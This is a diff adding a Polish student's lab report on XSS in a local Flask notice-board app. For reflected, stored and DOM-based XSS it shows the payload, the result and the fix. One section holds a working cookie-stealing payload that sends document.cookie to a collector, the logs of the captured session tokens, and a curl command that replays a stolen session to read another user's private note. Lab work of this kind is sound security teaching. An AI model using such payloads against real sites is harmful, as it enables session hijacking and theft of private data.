@@ -1,0 +1,204 @@
+Zadanie 1
+Strona zmieniona na czerwono - http://127.0.0.1:8080/szukaj?q=%3Cscript%3Edocument.body.style.background=%22red%22;document.title=%22XSS-odbity%22;%3C/script%3E
+W payload - 
+<script>document.body.style.background="red";document.title="XSS-odbity";</script>
+
+przed poprawka:
+
+<!doctype html>
+<meta charset='utf-8'>
+<title>Szukaj</title>
+<h1>
+    Wyniki wyszukiwania dla: <script>
+        document.body.style.background = "red";
+        document.title = "XSS-odbity";
+    </script>
+</h1>
+<ul></ul>
+<p>
+    <a href='/'>Powrót</a>
+</p>
+
+po poprawce:
+
+<!doctype html>
+<meta charset='utf-8'>
+<title>Szukaj</title>
+<h1>Wyniki wyszukiwania dla: &lt;script &gt;document.body.style.background=&quot;red &quot;;document.title=&quot;XSS-odbity &quot;;&lt;/script &gt;</h1>
+<ul></ul>
+<p>
+    <a href='/'>Powrót</a>
+</p>
+
+
+Naprawa podatnosci - app.py 37 linijka escape(fraza)
+Po naprawie szuka zwyklego slowa:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -i "http://127.0.0.1:8080/szukaj?q=konsultacje"
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.16
+Date: Fri, 13 Nov 2026 12:14:31 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 219
+Connection: close
+
+<!doctype html><meta charset='utf-8'><title>Szukaj</title><h1>Wyniki wyszukiwania dla: konsultacje</h1><ul><li>anna: Witajcie na tablicy ogłoszeń! Konsultacje w piątek o 12:00.</li></ul><p><a href='/'>Powrót</a></p>%       
+
+Zadanie 2
+
+payload w ogloszeniu:
+
+<img src=x onerror="new Image().src='http://localhost:8081/?c='+encodeURIComponent(document.cookie)">
+
+odczytane document.cookie z zbieracza przed poprawka:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % docker compose logs zbieracz
+zbieracz-1  | ZEBRANO: /test
+zbieracz-1  | ZEBRANO: /
+zbieracz-1  | ZEBRANO: /
+zbieracz-1  | ZEBRANO: /
+zbieracz-1  | ZEBRANO: /?c=session=eyJ1enl0a293bmlrIjoic3R1ZGVudCJ9.avcE8g.s-37ck-Gjxy8fZ-juKDNzT8BIU0
+zbieracz-1  | ZEBRANO: /?c=session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avcDUA.cT7iRzzh--HUNBqUFT_Iz3ClQ14
+zbieracz-1  | ZEBRANO: /?c=session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avcDUA.cT7iRzzh--HUNBqUFT_Iz3ClQ14
+zbieracz-1  | ZEBRANO: /?c=session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avcDUA.cT7iRzzh--HUNBqUFT_Iz3ClQ14
+
+uzycie session do odczytania notatki:
+
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -i -b "session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avcDUA.cT7iRzzh--HUNBqUFT_Iz3ClQ14" http://127.0.0.1:8080/notatka
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.16
+Date: Fri, 13 Nov 2026 12:43:39 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 481
+Vary: Cookie
+Connection: close
+
+<!doctype html>
+<html lang="pl">
+<head><meta charset="utf-8"><title>Notatka</title>
+<link rel="stylesheet" href="/static/styl.css"></head>
+<body>
+<nav><a href="/">Tablica</a> | <a href="/szukaj?q=">Szukaj</a> | <a href="/podglad">Podgląd</a> |
+<a href="/notatka">Moja notatka</a> | <a href="/logowanie">Logowanie</a> | <a href="/wyloguj">Wyloguj</a></nav>
+
+<h1>Notatka użytkownika anna</h1>
+<p>Prywatna notatka Anny: kod do szafki w pracowni 4721 (fikcyjny).</p>
+
+</body>
+</html>%                                             
+
+naglowki set-cookie:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -i -d "login=anna&haslo=anna-lab6" http://127.0.0.1:8080/logowanie
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.12.16
+Date: Fri, 13 Nov 2026 12:44:40 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 189
+Location: /
+Vary: Cookie
+Set-Cookie: session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avcGOA.xO9IZJ5KDUNSLczZBx0ACG1qun8; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/">/</a>. If not, click the link.
+
+10 linijka app.py zmiana wartosci na true
+
+
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -i -d "login=anna&haslo=anna-lab6" http://127.0.0.1:8080/logowanie
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.12.16
+Date: Fri, 13 Nov 2026 17:48:07 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 189
+Location: /
+Vary: Cookie
+Set-Cookie: session=eyJ1enl0a293bmlrIjoiYW5uYSJ9.avdNVw.UCsVZD_NtZbknEaaSTpcRrWP9IU; HttpOnly; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/">/</a>. If not, click the link.
+
+zbieracz-1  | ZEBRANO: /?c=
+zbieracz-1  | ZEBRANO: /?c=
+zbieracz-1  | ZEBRANO: /?c=
+
+Zadanie 3
+A1. <script>document.title='XSS-zapisany'</script>
+curl ...
+<li><b>anna</b>: <script>document.title='XSS-zapisany'</script></li>
+Tytul kary: XSS-zapisany
+A2. http://127.0.0.1:8080/podglad#<img src=x onerror="document.title='XSS-DOM'">
+Tytul karty XSS-DOM
+
+naprawa podatnosci
+- tablica.html 11 linijka: <li><b>{{ autor }}</b>: {{ tresc }}</li>
+- nowy plik podglad.js
+- podglad.html - zmiana od 6 linijki na - <div id="podglad"></div>
+<script src="{{ url_for('static', filename='podglad.js') }}"></script>
+- app.py - 75 naglowek CSP
+
+Po naprawie:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -s "http://127.0.0.1:8080/szukaj?q=%3Cscript%3Edocument.title=%27XSS-odbity%27%3C/script%3E"
+<!doctype html><meta charset='utf-8'><title>Szukaj</title><h1>Wyniki wyszukiwania dla: &lt;script&gt;document.title=&#x27;XSS-odbity&#x27;&lt;/script&gt;</h1><ul></ul><p><a href='/'>Powrót</a></p>% 
+
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -s http://127.0.0.1:8080/
+<!doctype html>
+<html lang="pl">
+<head><meta charset="utf-8"><title>Tablica ogłoszeń</title>
+<link rel="stylesheet" href="/static/styl.css"></head>
+<body>
+<nav><a href="/">Tablica</a> | <a href="/szukaj?q=">Szukaj</a> | <a href="/podglad">Podgląd</a> |
+<a href="/notatka">Moja notatka</a> | <a href="/logowanie">Logowanie</a> | <a href="/wyloguj">Wyloguj</a></nav>
+
+<h1>Tablica ogłoszeń</h1>
+<p><a href="/logowanie">Zaloguj się</a>, aby dodać ogłoszenie.</p>
+<ul>
+
+  <li><b>anna</b>: Witajcie na tablicy ogłoszeń! Konsultacje w piątek o 12:00.</li>
+
+  <li><b>student</b>: &lt;script&gt;document.title=&#39;XSS-zapisany&#39;&lt;/script&gt;</li>
+
+</ul>
+
+</body>
+</html>%                                  
+
+po wejsciu tutaj: http://127.0.0.1:8080/podglad#<img src=x onerror="document.title='XSS-DOM'">
+nie zmienia sie tytul strony i jest w podgladzie po prostu ten text <img...
+
+po dodaniu ogloszenia z polskimi znakami i pogrubieniem:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -s http://127.0.0.1:8080/
+<!doctype html>
+<html lang="pl">
+<head><meta charset="utf-8"><title>Tablica ogłoszeń</title>
+<link rel="stylesheet" href="/static/styl.css"></head>
+<body>
+<nav><a href="/">Tablica</a> | <a href="/szukaj?q=">Szukaj</a> | <a href="/podglad">Podgląd</a> |
+<a href="/notatka">Moja notatka</a> | <a href="/logowanie">Logowanie</a> | <a href="/wyloguj">Wyloguj</a></nav>
+
+<h1>Tablica ogłoszeń</h1>
+<p><a href="/logowanie">Zaloguj się</a>, aby dodać ogłoszenie.</p>
+<ul>
+
+  <li><b>anna</b>: Witajcie na tablicy ogłoszeń! Konsultacje w piątek o 12:00.</li>
+
+  <li><b>student</b>: &lt;script&gt;document.title=&#39;XSS-zapisany&#39;&lt;/script&gt;</li>
+
+  <li><b>student</b>: Zażółć gęślą jaźń: &lt;b&gt;pogrubienie&lt;/b&gt; &amp; &#34;cudzysłów&#34; &#39;apostrof&#39;</li>
+
+</ul>
+
+</body>
+</html>%                     
+
+naglowek csp:
+adam@MacBook-Air-Adam-4 pliki-dla-studentow % curl -i http://127.0.0.1:8080/ | grep -i content-security-policy
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   812  100   812    0     0  24263      0 --:--:-- --:--:-- --:--:-- 45111
+Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'
